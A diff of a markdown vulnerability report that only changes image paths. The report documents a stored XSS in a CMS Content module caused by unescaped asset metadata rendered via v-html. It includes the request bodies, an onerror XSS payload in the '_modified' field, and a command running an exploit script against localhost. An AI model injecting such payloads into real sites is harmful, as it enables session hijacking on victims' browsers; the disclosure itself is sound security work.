@@ -7,7 +7,7 @@ Stored XSS in Content module via unescaped asset field metadata (_modified) in f
 ## Walkthrough
 
 ### Root Cause:
-![Image 1](../evidence/image1.png)
+![Image 1](evidence/image1.png)
 
 builds <img> HTML with src and title interpolated straight from the asset object, then it’s placed via v-html.
 
@@ -41,7 +41,7 @@ Priority: u=0
 {"model":{"name":"xsstest3","label":"xsstest","type":"collection","fields":[{"name":"cover","type":"asset","label":"Cover"}],"preview":[],"group":"teztez","meta":null,"color":null,"revisions":false},"isUpdate":true}
 ```
 
-![Image 2](../evidence/image2.png)
+![Image 2](evidence/image2.png)
 
 
 ```
@@ -67,16 +67,16 @@ Priority: u=0
 {"item":{"cover":{"type":"image","_id":"x","mime":"image/png","_modified":"\"><img src=q onerror=alert(document.domain)>"}}}
 ```
 
-![Image 3](../evidence/image3.png)
+![Image 3](evidence/image3.png)
 
 
-![Image 4](../evidence/image4.png)
+![Image 4](evidence/image4.png)
 
 ```
 http://localhost:8080/content/collection/items/xsstest3
 ```
 
-![Image 5](../evidence/image5.png)
+![Image 5](evidence/image5.png)
 
 
 
@@ -88,6 +88,6 @@ http://localhost:8080/content/collection/items/xsstest3
 └─$ python3 exploit2_xss.py localhost 8080 admin Passw0rd!
 ```
 
-![Image 6](../evidence/image6.png)
+![Image 6](evidence/image6.png)
 
-![Image 7](../evidence/image7.png)
+![Image 7](evidence/image7.png)
